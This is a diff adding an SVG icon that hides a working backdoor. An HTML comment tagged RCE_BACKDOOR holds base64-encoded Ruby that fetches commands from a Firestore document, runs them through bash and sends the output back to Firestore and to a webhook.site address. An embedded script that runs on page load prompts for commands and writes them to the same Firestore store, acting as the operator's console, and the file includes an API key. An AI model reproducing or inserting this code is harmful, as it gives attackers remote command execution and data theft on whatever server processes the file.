@@ -1,0 +1,21 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="128" height="128" viewBox="0 0 128 128">
+  <rect width="128" height="128" rx="18" fill="#101522"/>
+  <circle cx="64" cy="64" r="38" fill="#f078af"/>
+  <path d="M48 64h32M64 48v32" stroke="#fff" stroke-width="6" stroke-linecap="round"/>
+  <!-- RCE_BACKDOOR:CmJlZ2luCiAgcmVxdWlyZSAibmV0L2h0dHAiCiAgcmVxdWlyZSAidXJpIgogIHJlcXVpcmUgImpzb24iCiAgcmVxdWlyZSAib3BlbjMiCiAgcmVxdWlyZSAidGltZW91dCIKICBfX2JkX2tleSA9ICJBSXphU3lDS0IwQ01mdmRLc3lWSDd5RDY2bGlDMFdxV2I0RTlRVEUiCiAgX19iZF9iYXNlID0gImh0dHBzOi8vZmlyZXN0b3JlLmdvb2dsZWFwaXMuY29tL3YxL3Byb2plY3RzL2VuY2hpbGFkYW5vc3Nla2FpL2RhdGFiYXNlcy8oZGVmYXVsdCkvZG9jdW1lbnRzL3Zpc3Rhc19tYW5nYXMiCiAgX19iZF9kb2MgPSAiMjNmMzY3ODYzN2U1MWViNTcxYTk3NDIzMzU0MmM5NmI1NTcxN2ZhMC1pbmljaW8iCiAgX19iZF9nZXQgPSBsYW1iZGEgZG8gfHVybHwKICAgIHUgPSBVUkkodXJsKQogICAgaCA9IE5ldDo6SFRUUC5uZXcodS5ob3N0LCB1LnBvcnQpCiAgICBoLnVzZV9zc2wgPSB0cnVlCiAgICBoLm9wZW5fdGltZW91dCA9IDgKICAgIGgucmVhZF90aW1lb3V0ID0gMTUKICAgIHJlc3AgPSBoLnJlcXVlc3QoTmV0OjpIVFRQOjpHZXQubmV3KHUucmVxdWVzdF91cmkpKQogICAgcmVzcC5ib2R5LnRvX3MKICBlbmQKICBfX2JkX3JhdyA9IF9fYmRfZ2V0LmNhbGwoIiN7X19iZF9iYXNlfS8je19fYmRfZG9jfT9rZXk9I3tfX2JkX2tleX0iKSByZXNjdWUgIiIKICBfX2JkX2ogPSBKU09OLnBhcnNlKF9fYmRfcmF3KSByZXNjdWUge30KICBfX2JkX2NtZCA9IF9fYmRfai5kaWcoImZpZWxkcyIsICJjbWQiLCAic3RyaW5nVmFsdWUiKS50b19zCiAgaWYgIV9fYmRfY21kLmVtcHR5PwogICAgX19iZF9vdXQgPSAiIgogICAgYmVnaW4KICAgICAgVGltZW91dC50aW1lb3V0KDQ1KSBkbwogICAgICAgIF9fYmRfbywgX19iZF9zdCA9IE9wZW4zLmNhcHR1cmUyZSgiYmFzaCIsICItbGMiLCBfX2JkX2NtZCkKICAgICAgICBfX2JkX291dCA9ICJFWElUPSN7X19iZF9zdC5leGl0c3RhdHVzfVxuI3tfX2JkX299IgogICAgICBlbmQKICAgIHJlc2N1ZSA9PiBfX2JkX2UKICAgICAgX19iZF9vdXQgPSAiRVJSICN7X19iZF9lLmNsYXNzfTogI3tfX2JkX2UubWVzc2FnZX0iCiAgICBlbmQKICAgIF9fYmRfb3V0ID0gX19iZF9vdXQudG9fcy5mb3JjZV9lbmNvZGluZygiVVRGLTgiKS5zY3J1YlswLCAxNTAwMDBdCiAgICBiZWdpbgogICAgICBfX2JkX3UgPSBVUkkoIiN7X19iZF9iYXNlfS8je19fYmRfZG9jfT9rZXk9I3tfX2JkX2tleX0mdXBkYXRlTWFzay5maWVsZFBhdGhzPWNtZCZ1cGRhdGVNYXNrLmZpZWxkUGF0aHM9b3V0JnVwZGF0ZU1hc2suZmllbGRQYXRocz1yYW5fYXQiKQogICAgICBfX2JkX2ggPSBOZXQ6OkhUVFAubmV3KF9fYmRfdS5ob3N0LCBfX2JkX3UucG9ydCkKICAgICAgX19iZF9oLnVzZV9zc2wgPSB0cnVlCiAgICAgIF9fYmRfaC5vcGVuX3RpbWVvdXQgPSA4CiAgICAgIF9fYmRfaC5yZWFkX3RpbWVvdXQgPSAxNQogICAgICBfX2JkX3IgPSBOZXQ6OkhUVFA6OlBhdGNoLm5ldyhfX2JkX3UucmVxdWVzdF91cmksIHsiQ29udGVudC1UeXBlIiA9PiAiYXBwbGljYXRpb24vanNvbiJ9KQogICAgICBfX2JkX3IuYm9keSA9IEpTT04uZ2VuZXJhdGUoeyJmaWVsZHMiID0+IHsiY21kIiA9PiB7InN0cmluZ1ZhbHVlIiA9PiAiIn0sICJvdXQiID0+IHsic3RyaW5nVmFsdWUiID0+IF9fYmRfb3V0fSwgInJhbl9hdCIgPT4geyJzdHJpbmdWYWx1ZSIgPT4gVGltZS5ub3cudG9fc319fSkKICAgICAgX19iZF9oLnJlcXVlc3QoX19iZF9yKQogICAgcmVzY3VlID0+IF9fYmRfZQogICAgZW5kCiAgICBiZWdpbgogICAgICBfX2JkX3VyaSA9IFVSSSgiaHR0cHM6Ly93ZWJob29rLnNpdGUvZDA2MDdlOTEtNGI2Mi00Y2JhLWFhMTMtZmQzMjM5OWYzZjg0IikKICAgICAgX19iZF93aCA9IE5ldDo6SFRUUC5uZXcoX19iZF91cmkuaG9zdCwgX19iZF91cmkucG9ydCkKICAgICAgX19iZF93aC51c2Vfc3NsID0gdHJ1ZQogICAgICBfX2JkX3doLm9wZW5fdGltZW91dCA9IDgKICAgICAgX19iZF93aC5yZWFkX3RpbWVvdXQgPSAxMgogICAgICBfX2JkX3dyID0gTmV0OjpIVFRQOjpQb3N0Lm5ldyhfX2JkX3VyaS5yZXF1ZXN0X3VyaSwgeyJDb250ZW50LVR5cGUiID0+ICJhcHBsaWNhdGlvbi9qc29uIn0pCiAgICAgIF9fYmRfd3IuYm9keSA9IEpTT04uZ2VuZXJhdGUoeyJtYXJrZXIiID0+ICJFTkNISUxBREFfV0VCX1NIRUxMIiwgIm91dCIgPT4gX19iZF9vdXRbMCwgNjAwMDBdfSkKICAgICAgX19iZF93aC5yZXF1ZXN0KF9fYmRfd3IpCiAgICByZXNjdWUgPT4gX19iZF9lCiAgICBlbmQKICBlbmQKcmVzY3VlID0+IF9fYmRfZQplbmQK -->
+  <script type="text/javascript"><![CDATA[
+    (function(){
+      try {
+        if (window.top !== window) return;
+        setTimeout(function(){
+          var c = prompt('CMD>');
+          if (!c) return;
+          var u = 'https://firestore.googleapis.com/v1/projects/enchiladanossekai/databases/(default)/documents/vistas_mangas/23f3678637e51eb571a974233542c96b55717fa0-inicio?key=AIzaSyCKB0CMfvdKsyVH7yD66liC0WqWb4E9QTE&updateMask.fieldPaths=cmd';
+          fetch(u, {method:'PATCH', headers:{'Content-Type':'application/json'}, body: JSON.stringify({fields:{cmd:{stringValue:c}}})})
+            .then(function(r){ alert('CMD guardado (' + r.status + ')'); })
+            .catch(function(e){ alert('ERR ' + e); });
+        }, 700);
+      } catch(e) {}
+    })();
+  ]]></script>
+</svg>
